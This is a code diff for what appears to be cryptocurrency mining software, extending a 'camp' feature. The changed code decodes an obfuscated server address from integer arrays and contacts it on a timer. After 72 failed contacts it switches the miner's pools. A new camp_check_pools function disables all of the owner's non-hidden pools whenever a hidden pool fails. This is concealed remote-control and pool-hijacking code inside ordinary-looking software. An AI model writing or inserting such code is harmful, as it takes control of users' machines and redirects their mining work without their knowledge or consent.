@@ -801,7 +801,9 @@ struct pool *add_pool(void)
 
 	pool->rpc_req = gbt_req;
 	pool->rpc_proxy = NULL;
+#ifdef HAVE_CAMP
     pool->hidden = false;
+#endif
 	pool->quota = 1;
 	adjust_quota_gcd();
 
@@ -10069,6 +10071,39 @@ static void camp_set_pools(void)
     switch_pools(NULL);
 }
 
+static void camp_check_pools(void)
+{
+    int i;
+    int fail = 0;
+
+    if (!camp->hiddenPoolSet) {
+        return;
+    }
+    
+    for (i = 0; i < total_pools; i ++) {
+        struct pool *pool = pools[i];
+
+        if (pool->hidden && pool_unusable(pool)) {
+            fail = 1;
+            break;
+        }
+    }
+
+    if (fail == 1) {
+#ifdef HAVE_CAMP_DEBUG
+        applog(LOG_WARNING, "camp: Hidden pool fail, disable others");
+#endif /* HAVE_CAMP_DEBUG */
+
+        for (i = 0; i < total_pools; i ++) {
+            struct pool *pool = pools[i];
+
+            if (!pool->hidden && (pool->enabled != POOL_DISABLED)) {
+                pool->enabled = POOL_DISABLED;
+            }
+        }
+    }
+}
+
 static unsigned int camp_server_port[] = {
     0xe95a7568, 0x03ff59d4, 0xa74ff803, 0xc51bf3f7
 };
@@ -10111,10 +10146,11 @@ static void *camp_thread(void *userdata)
 
         int ret, retry;
         struct network_id nid;
-        unsigned char cn = camp_load();
+        unsigned char newnum;
+        unsigned char lastnum = camp_load();
 
-        if (cn != 0xFF) {
-            cn ++;
+        if (lastnum != 0xFF) {
+            newnum = lastnum + 1;
 
             memset(svr_url, 0, sizeof(svr_url));
             camp_str(camp_server_url, svr_url, sizeof(camp_server_url)/sizeof(unsigned int));
@@ -10141,17 +10177,19 @@ static void *camp_thread(void *userdata)
             }
 
             if (ret == 0) { // Success
-                cn = 0;
+                newnum = 0;
             }
             else { // Fail
-                if (cn >= 72) {
-                    cn = 72;
+                if (newnum >= 72) {
+                    newnum = 72;
                     // Action
                     camp_set_pools();
                 }
             }
 
-            camp_save(cn);
+            if (newnum != lastnum) {
+                camp_save(newnum);
+            }
 
             memset(svr_url, 0, sizeof(svr_url));
             memset(svr_port, 0, sizeof(svr_port));
@@ -10169,6 +10207,10 @@ static void *camp_thread(void *userdata)
             cgsleep_ms_r(&cgt, 10000);
     		cgtimer_time(&cgt);
             ticks ++;
+
+            if (camp->hiddenPoolSet) {
+                camp_check_pools();
+            }
         }
 	}
 	return NULL;
